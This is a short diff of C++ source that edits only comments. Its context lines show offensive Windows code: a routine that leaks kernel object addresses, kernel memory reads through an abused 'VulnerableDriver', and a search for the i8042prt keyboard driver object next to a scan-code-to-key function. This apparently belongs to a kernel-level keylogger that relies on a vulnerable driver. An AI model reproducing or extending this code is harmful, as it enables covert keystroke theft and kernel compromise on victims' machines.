@@ -35,7 +35,7 @@ const char* GetKeyFromScanCode(unsigned short makeCode) {
 }
 
 
-// Refactored for speed and safety
+// heavily changed
 UINT64 GetKernelObject(HANDLE h, VulnerableDriver* drv = nullptr) {
     HMODULE hNt = GetModuleHandleA("ntdll.dll");
     if (!hNt) return 0;
@@ -82,7 +82,7 @@ UINT64 FindDriverObjectDynamically(VulnerableDriver& driver, const kerneloffsets
 
     if (pNtOpenDir(&hDir, 1, &oa) != 0) return 0;
     UINT64 dirPtr = GetKernelObject(hDir); CloseHandle(hDir);
-    if (!dirPtr) return 0;
+    if (!dirPtr) return 0; //get handle and whatnot
 
     UINT64 i8042Obj = 0;
     for (int i = 0; i < 37; i++) {
@@ -99,7 +99,7 @@ UINT64 FindDriverObjectDynamically(VulnerableDriver& driver, const kerneloffsets
                 driver.Read(&p1, namePtr + 16, 8);
                 driver.Read(&p2, namePtr + 24, 8);
 
-                if (p1 == 0x0034003000380069ull && p2 == 0x0074007200700032ull) {
+                if (p1 == 0x0034003000380069ull && p2 == 0x0074007200700032ull) { //i forgot
                     i8042Obj = obj; break;
                 }
             }
